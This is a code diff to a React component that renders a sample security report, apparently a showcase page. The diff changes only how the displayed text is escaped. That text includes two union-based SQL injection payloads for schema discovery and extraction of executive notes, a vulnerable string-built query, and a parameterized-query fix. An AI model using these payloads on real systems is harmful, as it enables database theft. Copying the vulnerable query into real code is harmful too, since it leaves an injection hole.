@@ -139,20 +139,20 @@ export default function SampleReportSection() {
 
                   {activeTab === 'poc' && (
                     <div className="text-xs font-mono text-slate-300 space-y-1.5 leading-relaxed bg-slate-900/80 p-3 rounded-lg border border-slate-800">
-                      <div className="text-emerald-400 font-semibold">// 1. Schema discovery via Repeater:</div>
-                      <div className="text-cyan-300 break-all">/about/0 UNION ALL SELECT group_concat(column_name),null,null,null,null FROM information_schema.columns WHERE table_name="people"</div>
-                      <div className="text-emerald-400 font-semibold mt-2">// 2. Sensitive executive data extraction:</div>
-                      <div className="text-cyan-300 break-all">/about/0 UNION ALL SELECT notes,null,null,null,null FROM people WHERE id=1</div>
+                      <div className="text-emerald-400 font-semibold">{'// 1. Schema discovery via Repeater:'}</div>
+                      <div className="text-cyan-300 break-all">{'/about/0 UNION ALL SELECT group_concat(column_name),null,null,null,null FROM information_schema.columns WHERE table_name="people"'}</div>
+                      <div className="text-emerald-400 font-semibold mt-2">{'// 2. Sensitive executive data extraction:'}</div>
+                      <div className="text-cyan-300 break-all">{'/about/0 UNION ALL SELECT notes,null,null,null,null FROM people WHERE id=1'}</div>
                     </div>
                   )}
 
                   {activeTab === 'remediation' && (
                     <div className="text-xs font-mono text-slate-300 space-y-1.5 leading-relaxed bg-slate-900/80 p-3 rounded-lg border border-slate-800">
-                      <div className="text-rose-400 font-semibold">// Vulnerable Anti-Pattern:</div>
-                      <div className="text-slate-400">const query = `SELECT * FROM people WHERE id = $&#123;req.params.id&#125;`;</div>
-                      <div className="text-emerald-400 font-semibold mt-2">// Secure Prepared Statement:</div>
-                      <div className="text-cyan-300">const query = 'SELECT id, name, title, bio FROM people WHERE id = $1';</div>
-                      <div className="text-cyan-300">const result = await db.query(query, [parseInt(id, 10)]);</div>
+                      <div className="text-rose-400 font-semibold">{'// Vulnerable Anti-Pattern:'}</div>
+                      <div className="text-slate-400">{'const query = `SELECT * FROM people WHERE id = ${req.params.id}`;'}</div>
+                      <div className="text-emerald-400 font-semibold mt-2">{'// Secure Prepared Statement:'}</div>
+                      <div className="text-cyan-300">{"const query = 'SELECT id, name, title, bio FROM people WHERE id = $1';"}</div>
+                      <div className="text-cyan-300">{'const result = await db.query(query, [parseInt(id, 10)]);'}</div>
                     </div>
                   )}
                 </div>
